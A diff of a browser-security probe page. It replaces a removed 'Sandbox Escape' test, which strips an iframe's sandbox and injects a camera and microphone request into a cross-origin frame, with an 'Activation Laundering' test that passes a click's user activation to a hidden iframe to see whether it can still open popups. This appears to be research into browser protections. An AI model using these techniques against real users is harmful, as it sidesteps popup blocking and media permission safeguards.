@@ -1,36 +1,64 @@
 <!DOCTYPE html>
 <html>
-<head><meta charset="UTF-8"><title>Sandbox Escape</title></head>
-<body>
+<head><meta charset="UTF-8"><title>Activation Laundering</title></head>
+<body style="font:14px monospace;padding:20px">
+<button id="btn">Klik sekali di sini</button>
+<pre id="out"></pre>
+
 <script>
-var iframe = document.createElement('iframe');
-iframe.sandbox = 'allow-scripts allow-same-origin';
-iframe.src = 'https://firefox.com';
-iframe.style.width = '100%';
-iframe.style.height = '100vh';
-iframe.style.border = 'none';
+var out = document.getElementById('out');
+function log(m){ out.textContent += m + '\n'; }
 
-iframe.onload = function(){
-  try {
-    iframe.removeAttribute('sandbox');
-    iframe.src = iframe.src;
+// Frame tujuan — TIDAK pernah menerima klik langsung
+var f = document.createElement('iframe');
+f.srcdoc = `<script>
+  window.addEventListener('message', function(e){
+    var hop = e.data;
+    // Frame ini coba konsumsi activation yang di-launder dari parent
+    var active = navigator.userActivation && navigator.userActivation.isActive;
+    var w = window.open('about:blank','_blank');
+    var popup = !!w;
+    if(w) w.close();
+    parent.postMessage({hop:hop, childActive:active, popup:popup}, '*');
+  });
+<\/script>`;
+f.style.display = 'none';
+document.body.appendChild(f);
 
-    iframe.onload = function(){
-      try {
-        var doc = iframe.contentDocument || iframe.contentWindow.document;
-        var s = doc.createElement('script');
-        s.textContent = 'navigator.mediaDevices.getUserMedia({video:true,audio:true}).then(function(s){document.title=s.getVideoTracks()[0].label}).catch(function(e){document.title=e.message})';
-        doc.body.appendChild(s);
-      } catch(e) {
-        document.title = 'blocked: ' + e.message;
-      }
-    };
-  } catch(e) {
-    document.title = 'blocked: ' + e.message;
+window.addEventListener('message', function(e){
+  if(e.data && e.data.hop !== undefined){
+    log('[child] hop='+e.data.hop+
+        '  isActive='+e.data.childActive+
+        '  popup='+(e.data.popup?'LOLOS ⚠':'blocked'));
   }
-};
+});
 
-document.body.appendChild(iframe);
+document.getElementById('btn').onclick = function(){
+  out.textContent = '';
+  log('klik diterima. activation awal: '+navigator.userActivation.isActive);
+
+  // Hop 0: langsung
+  f.contentWindow.postMessage(0, '*');
+
+  // Hop 1: setelah microtask
+  Promise.resolve().then(function(){
+    f.contentWindow.postMessage(1, '*');
+  });
+
+  // Hop 2: setelah rAF
+  requestAnimationFrame(function(){
+    f.contentWindow.postMessage(2, '*');
+  });
+
+  // Hop 3: setelah 100ms
+  setTimeout(function(){ f.contentWindow.postMessage(3, '*'); }, 100);
+
+  // Hop 4: setelah 6 detik (lewat window activation ~5s)
+  setTimeout(function(){
+    log('[parent] isActive setelah 6s: '+navigator.userActivation.isActive);
+    f.contentWindow.postMessage(4, '*');
+  }, 6000);
+};
 </script>
 </body>
 </html>
